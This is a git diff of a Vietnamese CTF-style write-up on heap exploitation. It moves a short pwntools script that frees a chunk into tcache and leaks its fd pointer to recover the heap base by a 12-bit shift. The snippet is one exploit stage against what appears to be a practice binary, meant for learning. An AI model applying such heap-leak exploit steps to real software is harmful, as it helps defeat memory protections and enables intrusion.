@@ -700,6 +700,20 @@ Trong đó:
 
 Đầu tiên cần tạo và free 1 chunk để đưa vào tcache bins.
 
+- Script:
+```py
+p.sendlineafter(b'>',b'1')    #tạo 1 chunk 
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')    #tạo chunk nữa tí khai thác
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+
+p.sendlineafter(b'>',b'2')    #free chunk đầu
+p.sendlineafter(b'>',b'0')
+```
+
 <img width="702" height="445" alt="image" src="https://github.com/user-attachments/assets/88e81dc0-0bba-43ba-92a4-800ca5ae24bf" />
 
 Quan sát chunk ta vừa free thì thấy giá trị nằm đầu tiên đó chính là fd pointer.
@@ -718,19 +732,8 @@ Giá trị fd có cấu trúc giống hệt heap base, chỉ có 3 bits cuối b
 
 Nếu như leak giá trị này ra và dịch trái 12 bit thì ta sẽ có được địa chỉ heap base.
 
-- Script:
+
 ```py
-p.sendlineafter(b'>',b'1')    #tạo 1 chunk 
-p.sendlineafter(b'>',b'1')
-p.sendlineafter(b'>',b'0')
-
-p.sendlineafter(b'>',b'1')    #tạo chunk nữa tí khai thác
-p.sendlineafter(b'>',b'1')
-p.sendlineafter(b'>',b'1')
-
-p.sendlineafter(b'>',b'2')    #free chunk đầu
-p.sendlineafter(b'>',b'0')
-
 p.sendlineafter(b'>',b'3')    #in ra fd pointer
 p.sendlineafter(b'>',b'0')
 p.recvuntil(b'name: ')
@@ -738,6 +741,9 @@ heap_leak=u64(p.recv(5)+b'\x00'*3)
 heap_leak=heap_leak<<12      #dịch trái 12 bít
 log.info('heap leak: '+hex(heap_leak))
 ```
+
+<img width="722" height="281" alt="image" src="https://github.com/user-attachments/assets/1c83546c-1843-45c1-8f2b-aadb1a9eef0a" />
+
 
 # RESULT
 
